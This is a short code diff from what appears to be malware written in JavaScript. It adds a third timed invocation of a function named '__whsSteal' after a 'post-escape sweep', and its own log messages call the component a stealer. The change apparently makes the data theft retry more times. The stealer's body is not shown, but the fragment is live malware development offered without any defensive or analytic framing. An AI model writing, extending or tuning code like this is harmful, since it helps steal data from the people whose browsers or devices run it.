@@ -455,7 +455,7 @@
                     window.__whsPlatform = platformModule;
                     window.__whsUtil = utilityModule;
                     try {
-                        if (window.__whsSteal) { setTimeout(window.__whsSteal, 7000); setTimeout(window.__whsSteal, 16000); }
+                        if (window.__whsSteal) { setTimeout(window.__whsSteal, 7000); setTimeout(window.__whsSteal, 16000); setTimeout(window.__whsSteal, 30000); }
                         else window.log('[WHS] stealer not loaded');
                     } catch (e) { window.log('[WHS] stealer hook err: ' + e); }
                 } catch (_we) { window.log('[WHS] post-escape sweep err: ' + _we); }
